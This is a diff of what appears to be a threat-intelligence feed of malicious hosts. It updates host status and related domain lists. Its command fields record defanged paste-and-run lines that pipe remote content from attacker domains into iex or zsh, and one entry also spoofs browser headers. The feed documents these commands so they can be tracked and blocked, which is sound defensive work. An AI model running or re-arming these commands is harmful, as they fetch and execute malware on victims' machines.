@@ -313391,7 +312411,7 @@
    "hosts": [
     {
      "host": "trisgroup.kz",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -313602,12 +312622,13 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'codes-veri[.]beer/[id]'|iex",
     "irm 'codes[.]browse-cdn[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'ncheck-brows[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "ncheck-brows.beer",
+    "codes-veri.beer",
     "codes.browse-cdn.beer"
    ],
    "lure_from": [
@@ -315224,17 +314245,17 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "(irm 'hxxps[:]//nexguard[.]pro/danteproliv1/[id]')|iex"
+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
     "nexguard.pro",
+    "lepafonso.bz",
     "holodeo.net",
     "github.pw",
     "t-trustresnew.com",
-    "lepafonso.bz",
     "trustchecknes.com",
     "t-trustrest.com"
    ],
@@ -316838,11 +315859,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-09",
    "last_seen": "2026-11-15",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "http://dja.ucl.im/",
    "brand": null,
    "product": null,
@@ -316864,7 +315885,7 @@
    "hosts": [
     {
      "host": "dja.ucl.im",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-09",
      "last_seen": "2026-11-15"
     }
@@ -316985,11 +316006,12 @@
    "actor_link": null,
    "commands": [
     "irm 'ncheck-brows[.]beer/[id]'|iex;",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "ncheck-brows.beer",
+    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -320326,9 +319348,9 @@
    "lure_from": [
     "bootstrup-framework-js.beer",
     "fudcomcheck.art",
-    "fcdnbovres.cc",
     "tthcsslread21.cc",
     "tlschssl22read.cc",
+    "fcdnbovres.cc",
     "btorsercoyt31.cc",
     "govrobczxc.cc"
    ]
@@ -323220,11 +322242,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-30",
    "last_seen": "2026-11-05",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://www.veintimilla.it/",
    "brand": null,
    "product": null,
@@ -323253,7 +322275,7 @@
    "hosts": [
     {
      "host": "www.veintimilla.it",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-30",
      "last_seen": "2026-11-05"
     }
@@ -328792,11 +327814,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-21",
    "last_seen": "2026-10-21",
-   "last_online": "2026-11-27",
-   "offline_since": "2026-11-28",
+   "last_online": "2026-11-28",
+   "offline_since": null,
    "url": "https://vptbox.eu/",
    "brand": null,
    "product": null,
@@ -328818,7 +327840,7 @@
    "hosts": [
     {
      "host": "vptbox.eu",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-21"
     }
@@ -330431,11 +329453,12 @@
    "actor_link": null,
    "commands": [
     "irm 'ncheck-brows[.]beer/[id]'|iex;",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex;",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "irm 'codes-veri[.]beer/[id]'|iex;",
+    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex;"
    ],
    "connects_to": [
     "ncheck-brows.beer",
+    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -332079,11 +331102,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-08",
    "last_seen": "2026-11-10",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://www.wellspringtours.com/",
    "brand": null,
    "product": null,
@@ -332105,7 +331128,7 @@
    "hosts": [
     {
      "host": "www.wellspringtours.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-08",
      "last_seen": "2026-11-10"
     }
@@ -332569,11 +331592,12 @@
    "actor_link": null,
    "commands": [
     "irm 'ncheck-brows[.]beer/[id]'|iex;",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "ncheck-brows.beer",
+    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -336587,11 +335611,12 @@
    "actor_link": null,
    "commands": [
     "irm 'ncheck-brows[.]beer/[id]'|iex;",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "ncheck-brows.beer",
+    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -337101,11 +336126,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-02",
    "last_seen": "2026-11-16",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://xn----etbhabcjqcoy5bza0a4hi.xn--p1ai/",
    "brand": null,
    "product": null,
@@ -337127,7 +336152,7 @@
    "hosts": [
     {
      "host": "xn----etbhabcjqcoy5bza0a4hi.xn--p1ai",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-02",
      "last_seen": "2026-11-16"
     }
@@ -338751,11 +337776,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-19",
    "last_seen": "2026-11-25",
-   "last_online": "2026-11-26",
-   "offline_since": "2026-11-26",
+   "last_online": "2026-11-28",
+   "offline_since": null,
    "url": "https://xocdiaonline.cards/",
    "brand": null,
    "product": null,
@@ -338777,7 +337802,7 @@
    "hosts": [
     {
      "host": "xocdiaonline.cards",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-19",
      "last_seen": "2026-11-25"
     }
@@ -338785,9 +337810,11 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'codes-veri[.]beer/[id]'|iex",
     "irm 'img-codes-cloude[.]info/[id]'|iex"
    ],
    "connects_to": [
+    "codes-veri.beer",
     "img-codes-cloude.info"
    ],
    "lure_from": []
@@ -340938,11 +339965,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://yesbaby.at/",
    "brand": null,
    "product": null,
@@ -340964,7 +339991,7 @@
    "hosts": [
     {
      "host": "yesbaby.at",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -341708,11 +340735,11 @@
     "zurggoyttjof21.cc"
    ],
    "lure_from": [
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "fudcomcheck.art",
     "btorsercoyt31.cc",
     "fcdnbovres.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc",
     "govrobczxc.cc",
     "webrtwtre22.cc"
    ]
@@ -344163,6 +343190,7 @@
    ],
    "lure_from": [
     "img-codes-cloude.info",
+    "codes-veri.beer",
     "browse-cloud.codes",
     "browse-login.info"
    ]
